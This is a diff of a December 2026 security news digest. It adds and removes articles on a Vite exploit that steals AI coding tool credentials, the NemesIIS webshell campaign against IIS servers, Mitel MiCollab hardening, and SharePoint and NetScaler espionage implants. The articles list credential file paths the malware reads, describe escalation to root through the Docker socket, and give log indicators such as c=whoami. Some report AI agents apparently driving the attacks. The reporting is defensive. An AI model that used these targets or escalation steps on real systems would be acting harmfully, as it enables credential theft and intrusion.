@@ -1,7 +1,170 @@
-# CI Overwatch digest: 2026-12-14 12:58 PHT
-1740 articles, grouped by category. Each article: heading with link, date · source · vendor, summary, then the full article text.
+# CI Overwatch digest: 2026-12-14 17:57 PHT
+1737 articles, grouped by category. Each article: heading with link, date · source · vendor, summary, then the full article text.
 
-## Vulnerabilities & Patching (478)
+## Vulnerabilities & Patching (471)
+### [Attackers Exploit Critical Vite Bug to Plant Backdoor Targeting Claude Code and Codex](https://thehackernews.com/2026/12/attackers-exploit-critical-vite-bug-to.html)
+2026-12-14 · The Hacker News · Anthropic
+
+> 1), a critical improper escaping vulnerability that could be exploited to read sensitive data or execute arbitrary code
+
+Threat actors are exploiting a recently patched security flaw impacting Vite to deliver a new implant designed to steal credentials and tokens associated with artificial intelligence (AI) coding tools like Anthropic Claude Code, OpenAI Codex, Google Antigravity, and Gemini CLI.
+
+The activity has been found to weaponize CVE-2026-140097 (CVSS score: 9.1), a critical improper escaping vulnerability that could be exploited to read sensitive data or execute arbitrary code. Successful exploitation requires Vite dev servers reachable from the network using the --host or server.host config option.
+
+The implant "listens on a hidden path, /_sw_rpc, inside the developer's own dev server, and it goes after the credentials of AI coding tools before anything else: the Claude Code login, including the copy macOS keeps in the Keychain, OpenAI Codex tokens, and Google OAuth tokens held by Antigravity and the Gemini CLI," Lupovis said.
+
+Specifically, the payload patches Node.js's "http.Server.prototype.emit" and "https.Server.prototype.emit" methods and parses any HTTPS POST request to a path ending in "/_sw_rpc" and then extracts and runs its as JavaScript inside the dev server.
+
+It also aims to extract credentials and tokens associated with the following AI coding tools -
+
+Anthropic Claude (~/.claude/.credentials.json, ~/.claude.json, and "Claude Code-credentials" item from the iCloud Keychain on macOS systems)
+
+OpenAI Codex (~/.codex/auth.json and searches for the OAuth client ID via a grep command)
+
+Google Antigravity (acp_token.json and state.vscdb)
+
+Files related to Gemini CLI (oauth_creds.json), OpenCode (antigravity-accounts.json), OpenClaw, Hermes
+
+Configurations for API relays such as cli-proxy-api, 9router and sub2api
+
+Environment variable (.env*)
+
+Amazon Web Services (~/.aws)
+
+Docker Compose
+
+Kubernetes (~/.kube/config)
+
+n8n (~/.n8n/config)
+
+Supabase
+
+Firebase
+
+Cloudflare Workers configurations
+
+In addition, the malware abuses the user's privileges to achieve privilege escalation and obtain root-level access. If the user has passwordless sudo (i.e., the ability to run commands without providing a password), it leverages it.
+
+If that's not the case, but the user can reach the Docker socket ("/var/run/docker.sock"), the toolkit starts a privileged container from a local image, mounts "/etc," and modifies the host's sudo configuration to grant passwordless sudo privileges.
+
+"It hides a /_sw_rpc endpoint inside the dev server, escalates to root through the Docker socket, plants an SSH key and takes the victim's own private key," Xavier Bellekens, CEO and co-founder of Lupovis, said in a statement shared with The Hacker News. "There is no C2: results come back inside the attacker's own requests."
+
+The threat intelligence company said it discovered three different versions of the implant that were used within a span of seven hours on December 12, 2026, adding that the activity is different from a different family called LILITH_VITE_V3 that targeted its sensors as early as November 15, 2026, which is two weeks earlier than the campaign that VulnCheck reported late last week.
+
+The attackers behind the activity have been found to employ five different methods to get the malicious payload into a Vite development server and exploit CVE-2026-140097 to retrieve information or execute code -
+
+Hiding code inside "import.meta.glob" that causes attacker-controlled JavaScript to be evaluated (used by versions 1 and 2 of the payload)
+
+Using the __vite-optional-peer-dep virtual module to inject the payload and return the results without making a separate outbound connection by modifying the Node.js's HTTP response handling mechanism to include the results as a JavaScript comment beginning with "//"
+
+Serving files like /proc/self/environ, /root/.claude/.credentials.json, and /root/.openclaw/openclaw.json to harvest sensitive data without executing a payload
+
+Splitting the malicious payload into smaller chunks to bypass restrictions on servers that impose limits on URL length
+
+Using a two-step loading process that introduces a stripped-down Base64-encoded stub that serves as conduit to decompress and execute the actual payload that's passed as a Base64URL argument (used by version 3 of the payload)
+
+Both the families -- /_sw_rpc and LILITH_VITE_V3 -- make use of the import.meta.glob technique and have a proclivity for going after AI coding tool credentials. According to Lupovis, 48 addresses located across 39 networks in 20 countries have been found to carry the former.
+
+Because the attacks target Vite dev servers reachable from the internet, the end goal appears to single out developer environments with an aim to harvest their credentials, particularly focusing on AI tools.
+
+"That user's home directory is where Claude Code, Codex, the Gemini CLI and Antigravity keep their logins," Lupovis said. "Those logins are subscriptions and API quota that can be resold through the very relay tools the payload also targets. They often carry access to company repositories and cloud accounts as well."
+
+Users who have dev servers exposed are advised to check for signs of compromise, and if detected, terminate the servers, remove the attacker's SSH key from the authorized_keys file, replace the public keys, revoke AI tool sessions, and rotate every secret accessible via an environment variable or configuration file.
+
+The active exploitation of CVE-2026-140097 has prompted the U.S. Cybersecurity and Infrastructure Security Agency (CISA) to add the flaw to its Known Exploited Vulnerabilities (KEV) catalog, requiring federal agencies to apply the fixes by December 14, 2026.
+
+### [NemesIIS Exploitation Hits 96 Organizations, Including US Government](https://securityaffairs.com/205454/hacking/nemesiis-exploitation-hits-96-organizations-including-us-government.html)
+2026-12-14 · Security Affairs
+
+> SOCRadar found no link between this incident and the NemesIIS attacks, but warned that state and local systems face multiple threats and that all IIS servers exposed before...
+
+NemesIIS attacks compromised 96 organizations, including US government bodies. Stolen MachineKeys and webshells survive patching.
+
+Microsoft fixed NemesIIS (CVE-2026-142748, CVSS score of 9.8) on December 8. The flaw sits in classic ASP.NET on IIS, and it lets an attacker run code on a server without logging in. A public proof of concept (PoC) appeared on GitHub the next day, and CISA added the bug to its Known Exploited Vulnerabilities catalog the same day.
+
+SOCRadar has been tracking the exploitation through exposed attacker servers that stage the tooling. One of them left its working directory open on three ports. Next to the exploit scripts and privilege escalation tools sat the operator’s own logs of every webshell it had planted, a webshell being a small hidden script that lets an attacker run commands on a server, with each shell’s URL, password and the Windows account it runs as.
+
+The timing is the first thing to read twice. The PoC’s first commit is dated December 9 at 07:58 UTC, and the operator’s logs have dated entries from 13:24 UTC the same day. That’s about five and a half hours, which is less than most patch meetings take to schedule.
+
+“The operator kept working after our first analysis, and files written through December 11 raise the counts in this post.” SOCRadar states. “The logs now record 150 webshells on 92 hosts at 78 organizations, up from 83 hosts at 65 organizations, and SYSTEM-level execution on 38 hosts, up from 25.”
+
+The logs now record 150 webshells on 92 hosts at 78 organizations, and SYSTEM-level execution on 38 hosts.
+
+Code also ran on 25 more hosts where no shell could be written. That brings the total to 96 organizations with confirmed code execution. At the operator’s last check, 52 of the backdoored hosts still returned command output.
+
+Here’s how the attack works. One crafted GET request is enough: characters placed in the URL path break out of the source code ASP.NET generates when it compiles a page, and the injected code runs when the page loads. The target needs classic ASP.NET on .NET Framework, legacy path handling turned on (the default when a site doesn’t target .NET Framework 4.6.2 or later) and the default cookieless session handling. A stock IIS site with no application installed is enough.
+
+The attacker used public exploit tools, adapting them to bypass web application firewalls and scan hundreds of targets. A staging server hosted 628 files, including scripts, target lists, scan results, exploit logs and webshells. It also provided a PowerShell webshell dropper and the GodPotato privilege escalation tool.
+
+The operator gathered targets from public DNS and certificate records, focusing on government systems and defense contractors. Automated scripts identified IIS and ASP.NET servers, detected their .NET versions and attempted exploitation. Successful attacks revealed server and application details.
+
+The attacker then installed hidden, password-protected webshells in application directories. Systems hosting multiple applications received separate backdoors. In some cases, the operator modified web.config to register a custom file extension as an ASP.NET page and deployed the same webshell on both backend servers of a load-balanced system.
+
+Read-only web roots only slowed the operator down. The earliest dated entries, from December 9, cover six federal hosts. On four of them code ran but the web root couldn’t be written, and each entry closes with “NO SHELL”. Later entries for two of those hosts record working shells with SYSTEM-level execution.
+
+The attacker used public privilege-escalation tools to turn webshell access into SYSTEM-level control. These tools abuse Windows service privileges to steal access tokens, while custom loaders helped deploy additional payloads. Some webshells run commands as SYSTEM with every request. SOCRadar’s latest count shows 38 hosts with SYSTEM access.
+
+The bigger risk remains after patching. The attacker extracted ASP.NET MachineKeys, used to sign and encrypt data exchanged with browsers, from more than 30 compromised hosts. These keys can help forge ViewState data and execute code again, even after the NemesIIS flaw is patched. Hidden webshells also remain active after the update, allowing attackers to retain access unless defenders remove them and address the compromise.
+
+“Is installing the NemesIIS patch enough?No. The update closes the injection flaw, but it leaves planted webshells in place and does nothing about MachineKeys stolen before it was installed.” continues the report. “Any server that was reachable while unpatched needs a webshell hunt, a MachineKey rotation and a review of secrets stored on the host.”
+
+SOCRadar reports that the attacker’s logs record access to local, state and federal government systems across more than 30 US states. The largest group was local government, with 80 hosts, followed by 17 state and 14 federal hosts across 11 entities. Other targets included a tribal government, a contractor and a foreign ministry. These figures come from the operator’s logs and have not been independently confirmed. Reconnaissance covered 4,944 hosts at 748 organizations, while target lists named more than 12,000 systems in 76 countries. Military systems appeared in scans and target lists, but SOCRadar found no evidence of successful exploitation.
+
+The files record access to the web servers themselves. They show no sign of lateral movement, Active Directory compromise, ransomware or bulk data theft. Still, three details widen the risk: shells ran under domain accounts on at least two hosts, one compromised server has a name that suggests a domain controller role, and several hosts were patched after the shells were placed.
+
+“A server that now rejects the exploit is not necessarily clean.” states SOCRadar.
+
+Maryland declared a state of emergency on December 11 after a cyberattack forced its unemployment benefits portal offline. Governor Wes Moore said an AI-driven campaign had affected at least 17 states.
+
+SOCRadar found no link between this incident and the NemesIIS attacks, but warned that state and local systems face multiple threats and that all IIS servers exposed before December 8 should be checked.
+
+The operator’s files suggest the use of an automated agent, with tasks tracked through numbered jobs, repeated script updates and notes partly written in Chinese. SOCRadar considers this consistent with an agentic offensive framework, but has only low to moderate confidence. No tool name or configuration was found, and the language used does not establish attribution.
+
+SOCRadar also identified eight servers staging NemesIIS tools. Their activities included targeting US federal agencies, Asian government and education organizations, an aviation supplier and a national laboratory. Different tools and targets suggest several operators are exploiting the same flaw.
+
+If you run IIS, start with the patch: install the December 8 .NET Framework updates on every server running classic ASP.NET. Then hunt. Search web roots and application folders for hidden .aspx and .ashx files with random names, and for web.config entries that register unusual extensions such as .q7x as ASP.NET pages. Look for unexpected DLLs, .bin, .b64 and .log files in C:\Windows\Temp and C:\ProgramData, including folders named like browser components.
+
+In the IIS logs, look for requests carrying parameters such as p= with c=whoami, c=host or c=mk, paths containing curly quotes or the U+2028 line separator, and the user agent nemesiis-cve-2026-142748-poc, which the operator’s exploit variants kept from the public PoC. On any server that was reachable before patching, set new explicit machineKey values for every application, rotate secrets stored in web.config and invalidate existing sessions. Disable the Print Spooler service where you don’t need it, and watch for app pool processes spawning cmd.exe or powershell.exe.
+
+Any server with a confirmed webshell should be treated as fully compromised. SYSTEM access means credentials may also be exposed, making a full rebuild safer than simply removing malicious files. SOCRadar provides file hashes, host artifacts and network indicators, plus a free tool to check whether a domain appeared in the campaign.
+
+The report warns that AI-assisted tools are speeding up exploitation, cutting the time from public PoC to large-scale attacks from weeks to days or even hours. In this campaign, one operator deployed exploit variants, bypassed firewalls, escalated privileges and stole keys across hundreds of targets in about two days. Organizations cannot afford patch cycles lasting weeks for internet-facing flaws with public exploits.
+
+“This campaign shows how quickly a single operator can now turn one into a full operation: exploit variants, WAF evasion, privilege escalation chains and MachineKey harvesting, built and run across hundreds of targets in about two days.” concludes the report. “The numbered intents and rapid script rewrites suggest an AI agent did much of that work, and ARTEX use was detected on two of the other servers. AI-assisted tooling appears to be cutting the time from PoC to mass exploitation from weeks to days, and in some cases to hours.”
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, newsletter)
+
+### [Mitel Issues Revised MiCollab Hardening Script for Actively Exploited Flaws Ahead of Patches](https://thehackernews.com/2026/12/mitel-issues-revised-micollab-hardening.html)
+2026-12-14 · The Hacker News
+
+> Mitel has released an updated version of a hardening script to assist customers with reducing their exposure following the disclosure of security flaws in MiCollab and MiVoice...
+
+Mitel has released an updated version of a hardening script to assist customers with reducing their exposure following the disclosure of security flaws in MiCollab and MiVoice Business Solution Virtual Instance (MiVB SVI) that it said are being actively exploited.
+
+"Partners and customers with MiCollab and MiVB SVI systems, particularly for systems accessible from untrusted networks, should apply the available mitigations to reduce exposure to exploitation without delay and/or take appropriate actions to reduce risk to their deployments," Mitel said in an advisory.
+
+Mitel said it was aware of the flaws being exploited, but did not reveal any information about the issue, when it detected the exploitation, or the potential impact.
+
+The following products are impacted by the flaws -
+
+MiCollab 10.3 (10.3.0.18) and earlier
+
+MiVoice Business Solution Virtual Instance R2.1.0.9 and earlier
+
+Mitel has provided configuration hardening guidance and scripts for MiCollab v10.3 and R2.1.0.9 to reduce exposure to exploitation. On December 10, 2026, it released an updated version of the MiCollab hardening script with "additional compatibility."
+
+The company did not disclose any details related to the nature of the attacks weaponizing these flaws, the threat actors behind them, or the scale of these efforts. However, it acknowledged that the overall severity of the security flaws is critical.
+
+Mitel also said it's currently developing security updates to address the issues, urging customers to apply the mitigations until they are available.
+
+The development comes weeks after the U.S. Cybersecurity and Infrastructure Security Agency (CISA) added five vulnerabilities in Mitel MiCollab to its Known Exploited Vulnerabilities (KEV) catalog, after a report from Accenture that an unknown threat actor may have been weaponizing the flaws as zero-days as part of an artificial intelligence (AI)-assisted data theft campaign.
+
+The vulnerabilities – CVE-2026-133275, CVE-2026-133303, CVE-2026-133311, CVE-2026-133323, and CVE-2026-133324 – could be exploited to upload arbitrary files, execute arbitrary commands, obtain sensitive information, and bypass authentication.
+
 ### [U.S. CISA adds Vite flaw to its Known Exploited Vulnerabilities catalog](https://securityaffairs.com/205403/security/u-s-cisa-adds-vite-flaw-to-its-known-exploited-vulnerabilities-catalog.html)
 2026-12-13 · Security Affairs
 
@@ -2669,90 +2832,6 @@ Costis recommended going a step beyond patching.
 
 CVE-2026-105519 has been added to the US Cybersecurity and Infrastructure Security Agency’s Known Exploited Vulnerabilities (KEV) catalog.
 
-### [TuxCare Pulse flags new vulnerabilities in software teams have already shipped](https://www.helpnetsecurity.com/2026/12/11/tuxcare-pulse/)
-2026-12-11 · Help Net Security
-
-> TuxCare has announced the launch of TuxCare Pulse, a web workspace that works with the TuxCare command-line tool (CLI)
-
-TuxCare has announced the launch of TuxCare Pulse, a web workspace that works with the TuxCare command-line tool (CLI). The CLI scans a project’s open source dependencies once and sends the list of packages and versions to Pulse. Pulse keeps that scan, checks it against every new vulnerability, and shows how to fix each finding on the version the team already runs.
-
-Most dependency scanners report what is vulnerable at the moment of the scan. A release that was clean when it shipped becomes vulnerable weeks or months later, when a new CVE is published for one of its dependencies, and the team often learns of it only at the next scan. Pulse closes that gap. It keeps each scan and rechecks it whenever a new security advisory is published, then alerts the team to affected software it has already shipped. The team does not have to rescan or rebuild to find out.
-
-“Security teams keep discovering new vulnerabilities in software they shipped months ago, and developers are then pulled into upgrades and migrations nobody planned for,” said Michael Canavan, Chief Revenue Officer at TuxCare.
-
-“Pulse changes that. You scan once and stay covered because every new CVE is checked against what you’ve already shipped. And when something turns up, the fix arrives in the exact version you’re running, so you can close the finding today and plan the upgrade on your own schedule. We want every team to be able to see that exposure for free, which is why the Pulse Team plan has no limit on users. We’re pleased to showcase this launch during Black Hat Europe.”
-
-Scan once, stay covered
-
-A developer runs a single command in the TuxCare CLI to scan a project’s dependencies. The CLI sends Pulse only package names and versions; nothing else leaves the customer’s environment. Pulse is a hosted service, so there is nothing for the team to deploy or maintain. Every plan includes a software bill of materials (SBOM) for each scanned repository, covering all of its dependencies.
-
-Teams can also add the CLI to their automated build process, where it can stop a build or code change from proceeding when it would introduce a dependency with a high-severity vulnerability, so the problem is caught before the software ships.
-
-Fix the CVE without a forced upgrade
-
-For each finding, Pulse shows the fix: either an upgrade to a fixed upstream version or a TuxCare build. A TuxCare build is a patched build of the exact package version the team runs today, built from source with the fix applied. TuxCare SecureChain supplies these builds while the upstream project still supports the version, and TuxCare Endless Lifecycle Support (ELS) continues them after upstream support ends, including the dependencies underneath the package. Teams get both through one plan and do not have to track end-of-life dates.
-
-Code and hosts in one workspace
-
-Pulse also scans Linux hosts and shows their vulnerabilities in the same workspace as the dependencies of the applications running on them. Infrastructure and operations teams see which hosts need patching, and security teams get one view of exposure across applications and the servers they run on.
-
-### [SharePoint Zero-Day Exploited Two Months Before Patch as Hackers Compromise NetScaler Firewalls](https://securityaffairs.com/205275/apt/sharepoint-zero-day-exploited-two-months-before-patch-as-hackers-compromise-netscaler-firewalls.html)
-2026-12-11 · Security Affairs
-
-> “Mandiant also identified PLUME CASTLE exploiting Microsoft SharePoint authentication bypass vulnerability CVE-2026-56164 as a zero-day in May 2026 (prior to Microsoft’s July...
-
-PLUME CASTLE exploited a SharePoint zero-day before its patch and used a persistent bootkit to compromise NetScaler firewalls.
-
-A suspected China-linked cyberespionage group has found a way to live inside firewalls and SharePoint servers without leaving much of a trace behind. Google’s Threat Intelligence Group, working with Mandiant, has published a detailed report on a cluster it calls PLUME CASTLE, formerly tracked as UNC6851. Microsoft tracks overlapping activity as Storm-2562.
-
-Google experts observed the group’s targets weren’t random.
-
-“Identified intrusions targeted telecommunications, aerospace, and other organizations in North America and Europe.” reads the report published by Google GTIG “The stealthy tradecraft, long-term access, and theft of data including intellectual property from select targets suggest that the threat group’s primary motivation is intelligence gathering, rather than financially motivated cyber crime.”
-
-Google assesses with high confidence that PLUME CASTLE is behind this activity, and it reads the pattern as intelligence gathering rather than profit.
-
-Two routes led from the internet into these networks. One ran through internet-facing Microsoft SharePoint servers, exploited directly for code execution. The other went through Citrix NetScaler gateways at the perimeter, chained into Citrix StoreFront IIS servers sitting just behind them, which then opened a path into the internal Windows domain.
-
-The NetScaler side of the operation shows real patience. The attackers built a bootkit called FLASHHILL that replaces the appliance’s FreeBSD bootloader and patches the in-memory filesystem right before the kernel starts, without ever touching the compressed kernel file on disk. That’s a deliberate choice: a standard reboot, firmware upgrade or even a configuration reset doesn’t remove it, because none of those steps check the thing FLASHHILL actually modifies.
-
-A second tool, SMOKEHILL, is a trojanized version of the bsdtar utility that quietly backs up FLASHHILL before a firmware upgrade and restores it afterward. Between the two, the appliance’s own update process becomes the mechanism that keeps the backdoor alive. It’s the security equivalent of a burglar who reinstalls your deadbolt for you, just slightly modified.
-
-Inside the compromised NetScaler, the group deployed WINDHILL, an Apache module backdoor rather than a conventional webshell. It runs commands, manages files and provides an internal proxy, and it suppresses its own access log entries so admins reviewing logs won’t see the requests at all.
-
-“WINDHILL is an Apache HTTP Server backdoor module written in C that provides arbitrary command execution. It supports file system manipulation and network proxying capabilities while actively suppressing access logs.” continues the report. “Alongside REGEORG.NEO and hidden NetScaler routing rules, WINDHILL turns compromised perimeter appliances into stealthy command-and-control (C2) relays into internal Windows servers.”
-
-The module uses a static RC4 key in its handshake, which cuts both ways: it’s quiet in production, but a captured handshake lets defenders decrypt it after the fact.
-
-On the Windows side, the group’s centerpiece is COLDSTART, a modular .NET framework built to run entirely in memory. It has nine core assemblies and 30 plugins, and Google calls it one of the most expansive memory-only frameworks Mandiant saw all year.
-
-“On Windows servers, the threat actor operated primarily in volatile process memory, which allowed them to largely evade EDR detection.” GTIG reports.
-
-Living only in RAM means a reboot wipes it out, which is exactly why the group kept finding new ways back in.
-
-The attackers used three different webshells, each designed for a specific server. PEATWIRE disguises itself as a normal SharePoint SignOut page and steals two important security keys, called ValidationKey and DecryptionKey. These keys can be used to create fake session data that looks legitimate. FLOATWIRE targets StoreFront servers and reveals security keys automatically generated by ASP.NET when someone sends a specific token in an unusual HTTP header. PHASEWIRE is hidden in a malicious global.asax file. It decrypts incoming commands using a built-in key and executes them through a .NET component.
-
-Once COLDSTART’s plugins are active, the attackers have a wide range of tools to explore and control the compromised network. They can discover users and systems in Active Directory, find shared folders, and move between machines using Windows remote administration tools such as WinRM and WMI. They can also create fraudulent digital certificates through Active Directory Certificate Services and steal credentials used to access SharePoint databases. To steal files without attracting attention, one plugin splits them into smaller pieces and disguises the network traffic as ordinary JPEG images. Other tools weaken security monitoring by interfering with AMSI and ETW, two Windows technologies used to detect and record suspicious activity. The attackers can also change file timestamps to make malicious files appear older and less suspicious.
-
-The attackers also found a way to bypass authentication on NetScaler gateways. They added hidden rules to the devices’ configuration files. These rules allowed requests containing specific HTTP headers to skip both the normal login process and multi-factor authentication, giving attackers direct access to internal servers. The problem is that these rules are copied between NetScaler devices configured for high availability and can also survive configuration backups. As a result, cleaning one gateway is not enough
-
-The SharePoint zero-day is the part that should worry defenders most, because of the timing.
-
-“Mandiant also identified PLUME CASTLE exploiting Microsoft SharePoint authentication bypass vulnerability CVE-2026-56164 as a zero-day in May 2026 (prior to Microsoft’s July 2026 security update) to re-establish fileless access to previously compromised and recently patched SharePoint servers.” Google states. “Mandiant submitted details regarding the zero-day flaw to Microsoft, prompting the issuance of an official security bulletin.”
-
-In other words, the group had already been inside these specific servers, lost access when Microsoft shipped earlier fixes, and found a fresh unpatched flaw to walk right back in through, two months before anyone outside the attack knew the flaw existed.
-
-PLUME CASTLE showed patience and careful planning, combining known and zero-day vulnerabilities with a bootkit that survives firmware updates. When an antivirus product detected one of its tools, the group stopped its activity for three weeks before returning with a zero-day exploit. It also hid its real location by routing attacks through suspected compromised VoIP systems, PBX equipment, NAS devices and routers. Combined with malware that runs only in memory, these techniques helped the attackers stay hidden and maintain access even when defenders tried to clean infected systems.
-
-Citrix has updated its security scanner to help NetScaler administrators check whether their devices have been compromised. Organizations should also install the latest SharePoint and NetScaler updates, disable anonymous access on public-facing SharePoint applications, restrict insecure deserialization and enable more detailed IIS logging. These steps can help detect suspicious activity that standard logs might miss. The key lesson is that a firewall that continues to work normally after a reboot is not necessarily clean. Attackers may have installed backdoors designed to survive updates and restarts.
-
-To help defenders detect and investigate the activity described in the report, Google has released indicators of compromise (IOCs) to registered users through a GTI Collection.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, SharePoint)
-
 ### [CISA Adds One Known Exploited Vulnerability to Catalog](https://www.cisa.gov/news-events/alerts/2026/12/11/cisa-adds-one-known-exploited-vulnerability-catalog)
 2026-12-11 · CISA Advisories
 
@@ -2919,49 +2998,6 @@ The researchers recommended in the post that organizations migrate to Python’s
 For organizations that cannot switch quickly, Trail of Bits has released meteorjson, a fork of orjson 3.13 that keeps the same API. The firm committed to fixing confirmed vulnerabilities in it until May 31, 2027, with no guarantee of support after that.
 
 Kadakia advised starting with what is running in production, tracing which package pulled in orjson, and prioritizing authorization services and multi-tenant workers. “Start migrating now,” he said, recommending meteorjson only “as a temporary bridge” with “a migration date well before its support ends.”
-
-### [Microsoft rushes out emergency patch for new exploited IIS vulnerability (CVE-2026-105519)](https://www.helpnetsecurity.com/2026/12/11/microsoft-iis-cve-2026-105519-exploitation/)
-2026-12-11 · Help Net Security
-
-> Admins who patched their Internet Information Services (IIS) servers against NemesIIS this week have another urgent update to install, because attackers are exploiting a...
-
-Admins who patched their Internet Information Services (IIS) servers against NemesIIS this week have another urgent update to install, because attackers are exploiting a separate IIS flaw that got an out-of-band fix on Thursday, Microsoft has warned.
-
-The vulnerability, CVE-2026-105519 (CVSS score 8.1), is a path equivalence bug that lets an unauthenticated attacker get around application access restrictions by sending a specially crafted request.
-
-“Depending on how an application is configured, exploitation could expose sensitive information, allow access to protected functionality, cause a denial of service, or lead to remote code execution,” the company said.
-
-The attack works only against applications that use ASP.NET Forms authentication together with configuration-based access restrictions on a protected endpoint.
-
-Censys counts about 2 million hosts running IIS, and around 72,000 of them appear to present a login consistent with Forms authentication, though the company notes that this doesn’t confirm a host is vulnerable.
-
-“We’re aware of active exploitation and strongly recommend that customers install the update as soon as possible and complete any required restarts,” Microsoft wrote on X.
-
-Thursday’s emergency update came two days after Microsoft patched NemesIIS (CVE-2026-142748) in .NET Framework. That remote code execution flaw is in ASP.NET, though attackers trigger it with a web request sent to IIS. Exploitation started less than a day after those fixes landed, and Huntress has counted more than 2,000 impacted hosts. Some intruders went after database connection strings, cloud credentials and ASP.NET machine keys.
-
-Patches, restarts and machine keys
-
-“And yes, you also need to install the newly released (today) patch for CVE-2026-105519 to fully protect IIS. Microsoft had done a partial fix by fixing the ASPnet vuln but hadn’t fixed an IIS issue,” security researcher Kevin Beaumont wrote on Mastodon.
-
-His list for admins includes the December 2026 OS security patch and the latest .NET Framework update, both released on Tuesday, along with Thursday’s out-of-band update.
-
-“It is a mess. You also need to roll machinekeys if you didn’t patch yet,” he added.
-
-In a follow-up post, Beaumont said the new bug is less severe than NemesIIS, but should still be patched. “Microsoft probably needs to look in depth at IIS to see if it can be hardened again. It has too much attack surface bolted on,” he noted.
-
-Microsoft recommends starting with internet-facing IIS servers and those hosting sensitive applications or data, then moving on to the rest. Servers stay vulnerable until the restart after installation is complete.
-
-Organizations that skipped Tuesday’s Windows security updates can install the cumulative out-of-band package instead, which gets them both sets of Windows fixes with one restart. The .NET Framework update that fixes NemesIIS is a separate install.
-
-For applications behind Azure Front Door, the company offers web application firewall rules as a stopgap, and stresses that they don’t replace the patch.
-
-“If you suspect or detect threat actor activity on a server running classic ASP.NET on .NET Framework, investigate whether ASP.NET machine keys or other sensitive information may have been exposed. Rotate any compromised machine keys using Microsoft-supported guidance,” the company advised.
-
-The keys matter because “attackers may use stolen machine keys to maintain access after the security update is installed.”
-
-“Rotating machine keys can affect authentication and protected application data, so plan changes carefully. If a server may have been compromised, investigate and remediate the affected system. Rotating keys alone does not remove attacker access or replace the security update,” Microsoft cautioned.
-
-CISA added CVE-2026-105519 to its Known Exploited Vulnerabilities catalog on Thursday and gave US federal civilian agencies until December 13 to fix it.
 
 ### [Post-quantum Readiness Starts With Visibility: What Rapid7 Vulnerability Management Can Already Show You](https://www.rapid7.com/blog/post/post-quantum-readiness-starts-with-visibility-what-rapid7-vulnerability-management-can-already-show-you)
 2026-12-11 · Rapid7 Blog · SentinelOne
@@ -3165,41 +3201,6 @@ To defend against the threat, organizations are recommended to patch Microsoft S
 "As loud, broad agentic attacks overwhelm organizations, it's important to remember that there are still espionage operations that prefer stealth and persistence over speed and scale, and they will get lost in the noise," John Hultquist, chief analyst at Google Threat Intelligence Group, said in a statement shared with The Hacker News.
 
 "The apex predators aren't going away, and they are undoubtedly using this powerful technology in less obvious ways to enhance their operations. Defenders can’t afford to let the noise distract them – proactive threat hunting and visibility into edge appliances remain essential to catching the quietest, most capable adversaries."
-
-### [Microsoft Ships Out-of-Band Fix for Another Exploited IIS Flaw](https://www.securityweek.com/microsoft-ships-out-of-band-fix-for-another-exploited-iis-flaw/)
-2026-12-11 · SecurityWeek
-
-> Microsoft on Thursday rolled out emergency patches for a high-severity vulnerability in Internet Information Services (IIS) that has been exploited as a zero-day
-
-Microsoft on Thursday rolled out emergency patches for a high-severity vulnerability in Internet Information Services (IIS) that has been exploited as a zero-day.
-
-Tracked as CVE-2026-105519 (CVSS score of 8.1), the flaw is described as an improper resolution of path equivalence that could allow unauthenticated attackers to disclose information, access restricted functionality, cause a denial-of-service (DoS) condition, or achieve remote code execution (RCE).
-
-“Because this vulnerability has been publicly disclosed and is being actively exploited, we’re releasing this update outside our regular monthly schedule so customers can protect affected systems sooner,” Microsoft notes in fresh IIS update guidance.
-
-CVE-2026-105519’s exploitation, the tech giant notes, requires that the affected application uses ASP.NET Forms authentication and configuration-based access restrictions on a protected endpoint. These are administrator-controlled settings that are not present in every deployment.
-
-“An unauthenticated attacker could exploit this vulnerability without user interaction by sending a specially crafted network request to an affected IIS application,” Microsoft explains in its advisory.
-
-The tech giant urges customers to apply the security update as soon as possible, prioritizing internet-facing IIS servers and systems running sensitive or business-critical applications.
-
-Advertisement. Scroll to continue reading.
-
-Per Microsoft’s guidance, organizations should apply the latest Windows and .NET Framework security updates, restart the affected systems, confirm that the updates were successfully installed, and look for potential signs of compromise.
-
-“If you suspect or detect threat actor activity on a server running classic ASP.NET on .NET Framework, investigate whether ASP.NET machine keys or other sensitive information may have been exposed. Rotate any compromised machine keys using Microsoft-supported guidance,” Microsoft notes.
-
-Microsoft also recommends configuring recommended custom Azure WAF rules for Azure Front Door, Azure Application Gateway, or Azure Application Gateway for Containers as a mitigation until deploying the security update.
-
-According to internet intelligence provider Censys, there are more than 2 million web-accessible hosts running IIS. The company also identified approximately 17.8 million IIS web properties.
-
-The specific configurations required to trigger the exploited bug, however, narrow the potentially vulnerable population to approximately 72,000 IIS hosts and about 520,000 IIS web properties.
-
-“Those servers are where an audit for the second condition starts. The signal is consistent with Forms authentication but does not confirm it, and a login served somewhere other than the first response does not show, so the figure is neither a count of applications that use Forms authentication nor of vulnerable servers,” Censys notes.
-
-On Thursday, the US cybersecurity agency CISA added the security defect to its Known Exploited Vulnerabilities (KEV) catalog, urging federal agencies to patch it by December 13, in line with BOD 26-04 requirements, and to check for signs of prior intrusion.
-
-CVE-2026-105519 is the third IIS flaw to make the headlines over the past three days, after NemesIIS, a .NET Framework flaw exploited hours after disclosure, and IIS2Bleed, a high-severity issue exposing ASP.NET machineKey values. IIS2Bleed has not been exploited, but could be chained to achieve RCE.
 
 ### [Citrix Patches Six Critical NetScaler Flaws That Could Allow RCE and Authentication Bypass](https://thehackernews.com/2026/12/citrix-patches-six-critical-netscaler.html)
 2026-12-11 · The Hacker News
@@ -3569,20 +3570,16 @@ Join Tenable's Research Special Operations (RSO) Team on Tenable Connect for fur
 
 Learn more about Tenable One, the Exposure Management Platform for the modern attack surface.
 
-### [NemesIIS (CVE-2026-142748) – Sophos Managed Risk Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-managed-risk-guidance)
+### [NemesIIS (CVE-2026-142748) – Sophos EDR and XDR Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-edr-and-xdr-guidance)
 2026-12-11 · Sophos Blogs · Sophos
 
-> Open the latest external vulnerability and attack surface management reports in Report History
+> Use the Threat Hunt Assistant
 
-Please refer to the guidance below for Sophos Managed Risk. We will continue to update this page as the situation changes if any additional actions are recommended for this product.
